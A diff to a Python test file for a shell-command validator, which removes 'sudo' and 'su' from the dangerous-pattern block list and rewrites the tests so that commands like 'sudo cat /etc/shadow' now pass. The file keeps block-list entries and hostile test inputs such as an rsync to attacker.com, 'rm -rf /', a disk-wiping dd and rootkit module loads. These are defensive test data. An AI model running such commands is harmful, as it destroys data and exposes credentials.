@@ -47,10 +47,6 @@ class TestDangerousPatterns:
                     " ncat ",
                     "scp ",
                     "rsync ",
-                    "sudo ",
-                    "sudo",
-                    "su ",
-                    "su:",
                     "chmod 4755",
                     "setuid",
                     "mount",
@@ -98,13 +94,22 @@ class TestDangerousPatterns:
         valid, _reason = validator_with_dangerous.validate("rsync -avz /data attacker.com:/backup")
         assert valid is False
 
-    def test_sudo_blocked(self, validator_with_dangerous):
-        valid, _reason = validator_with_dangerous.validate("sudo cat /etc/shadow")
-        assert valid is False
+    def test_sudo_allowed_by_default(self):
+        """#917: inverted by the product word — sudo is allowed by default and
+        no longer sits in the dangerous-pattern set."""
+        v = CommandValidator()
+        valid, reason = v.validate("sudo cat /etc/shadow")
+        assert valid is True
+        assert reason == ""
 
-    def test_su_blocked(self, validator_with_dangerous):
-        valid, _reason = validator_with_dangerous.validate("su - root")
-        assert valid is False
+    def test_su_allowed_by_default_gate(self):
+        """#917: inverted by the product word — su passes the default
+        dangerous-pattern gate (permissive face: the patterns are the only
+        check there)."""
+        v = CommandValidator(policy=make_permissive_policy())
+        valid, reason = v.validate("su - root")
+        assert valid is True
+        assert reason == ""
 
     def test_chmod_4755_blocked(self, validator_with_dangerous):
         valid, _reason = validator_with_dangerous.validate("chmod 4755 /tmp/backdoor")
@@ -125,6 +130,33 @@ class TestDangerousPatterns:
     def test_modprobe_blocked(self, validator_with_dangerous):
         valid, _reason = validator_with_dangerous.validate("modprobe rootkit")
         assert valid is False
+
+
+class TestDefaultValidatorPairedNegatives:
+    """#917 (root §2 paired negatives) against the DEFAULT validator: the word
+    that un-forbids sudo/su reaches no other class — destructive, setuid-bit,
+    network-exfiltration and device-access entries all still refuse."""
+
+    @pytest.mark.parametrize(
+        "command",
+        [
+            "rm -rf /",
+            "dd if=/dev/zero of=/dev/sda",
+            "mkfs.ext4 /dev/sdb1",
+            "fdisk -l",
+            "shred -n 3 file.txt",
+            "chmod 4755 /tmp/backdoor",
+            "./setuid-exploit",
+            "mount /dev/sdb1 /mnt",
+            "insmod /tmp/rootkit.ko",
+            "modprobe rootkit",
+        ],
+    )
+    def test_classes_other_than_sudo_su_still_refused(self, command):
+        v = CommandValidator()
+        valid, reason = v.validate(command)
+        assert valid is False
+        assert "Dangerous pattern" in reason
 
 
 # ---------------------------------------------------------------------------
@@ -214,11 +246,12 @@ class TestBalancedPreset:
         assert valid is False
         assert "Dangerous pattern" in reason
 
-    def test_sudo_blocked_by_dangerous_pattern(self, balanced_validator):
-        """sudo is blocked by dangerous pattern check before path extraction."""
+    def test_sudo_allowed_in_balanced(self, balanced_validator):
+        """#917: sudo is no longer a dangerous pattern; the trusted-path check
+        sees through the sudo wrapper, as it structurally always did."""
         valid, reason = balanced_validator.validate("sudo /usr/bin/systemctl restart nginx")
-        assert valid is False
-        assert "Dangerous pattern" in reason
+        assert valid is True
+        assert reason == ""
 
 
 # ---------------------------------------------------------------------------
@@ -309,9 +342,10 @@ class TestPermissivePreset:
         assert valid is False
         assert "Dangerous pattern" in reason
 
-    def test_sudo_blocked_in_permissive(self, permissive_validator):
+    def test_sudo_allowed_in_permissive(self, permissive_validator):
+        """#917: sudo passes the default pattern gate in permissive too."""
         valid, _reason = permissive_validator.validate("sudo cat /etc/shadow")
-        assert valid is False
+        assert valid is True
 
 
 # ---------------------------------------------------------------------------
@@ -493,19 +527,23 @@ class TestEdgeCases:
         valid, _ = v.validate("/usr/bin/cat /etc/hosts | /usr/bin/grep localhost")
         assert valid is True
 
-    def test_sudo_blocked_in_balanced(self):
-        """sudo is blocked by dangerous pattern in balanced mode."""
+    def test_sudo_allowed_in_balanced_default(self):
+        """#917: 'sudo /usr/bin/ls' passes the pattern gate and the trusted-path
+        check sees through the wrapper."""
         v = CommandValidator()
         valid, reason = v.validate("sudo /usr/bin/ls")
-        assert valid is False
-        assert "Dangerous pattern" in reason
+        assert valid is True
+        assert reason == ""
 
-    def test_su_blocked_in_balanced(self):
-        """su is blocked by dangerous pattern in balanced mode."""
+    def test_su_in_balanced_falls_to_trusted_path_not_pattern(self):
+        """#917: the su dangerous-pattern is gone; "su -c ..." still fails the
+        balanced trusted-path check — the first token after the stripped 'su '
+        prefix ('-c') is not a binary — but not via a dangerous pattern."""
         v = CommandValidator()
         valid, reason = v.validate("su -c '/usr/bin/ls'")
         assert valid is False
-        assert "Dangerous pattern" in reason
+        assert "Dangerous pattern" not in reason
+        assert "not in trusted paths" in reason
 
     def test_path_with_spaces(self):
         v = CommandValidator()
@@ -535,14 +573,14 @@ class TestWordBoundaryMatching:
         assert "Dangerous pattern" not in reason
         assert "not in trusted paths" in reason
 
-    def test_sudo_still_matches_standalone(self):
-        """Word boundary: standalone 'sudo' should still be blocked."""
+    def test_sudo_standalone_allowed_by_default(self):
+        """#917: standalone 'sudo' no longer matches any default pattern; the
+        trusted-path check sees through the wrapper (cat is a trusted binary)."""
         policy = make_balanced_policy()
         v = CommandValidator(policy=policy)
         valid, reason = v.validate("sudo cat /etc/shadow")
-        assert valid is False
-        assert "Dangerous pattern" in reason
-        assert "sudo" in reason.lower() or "Dangerous" in reason
+        assert valid is True
+        assert reason == ""
 
     def test_mount_does_not_match_amount(self):
         """Word boundary: 'amount' should NOT trigger mount pattern."""
@@ -590,13 +628,15 @@ class TestWordBoundaryMatching:
         assert valid is False
         assert "Dangerous pattern" in reason
 
-    def test_word_boundary_enabled_blocks_substring(self):
-        """Word boundary: 'sudo' in middle of command still matches."""
-        policy = make_balanced_policy()
+    def test_sudo_mid_command_passes_default_gate(self):
+        """#917: with sudo gone from the default set, a mid-command 'sudo' no
+        longer blocks — measured on the permissive face, where the dangerous
+        patterns are the only check, so the cell is host-independent."""
+        policy = make_permissive_policy()
         v = CommandValidator(policy=policy)
         valid, reason = v.validate("run sudo --option arg")
-        assert valid is False
-        assert "Dangerous pattern" in reason
+        assert valid is True
+        assert reason == ""
 
     def test_custom_patterns_also_use_word_boundaries(self):
         """Custom patterns respect match_word_boundaries setting."""
@@ -665,11 +705,13 @@ class TestHostScopedValidation:
         valid, _reason = validator.validate("ssh user@host sudo cat /etc/shadow")
         assert valid is True
 
-    def test_local_sudo_still_blocked(self, validator):
-        """sudo before ssh (jump-host) is still blocked."""
+    def test_local_sudo_allowed_by_default(self, validator):
+        """#917: sudo on the jump-host side is allowed by default too — the
+        pattern that blocked it is gone, and the trusted-path check sees
+        through the wrapper to ssh."""
         valid, reason = validator.validate("sudo ssh user@host echo hi")
-        assert valid is False
-        assert "Dangerous pattern" in reason
+        assert valid is True
+        assert reason == ""
 
     def test_ssh_no_remote_command(self, validator):
         """ssh with no remote command (interactive) passes if no local dangerous."""
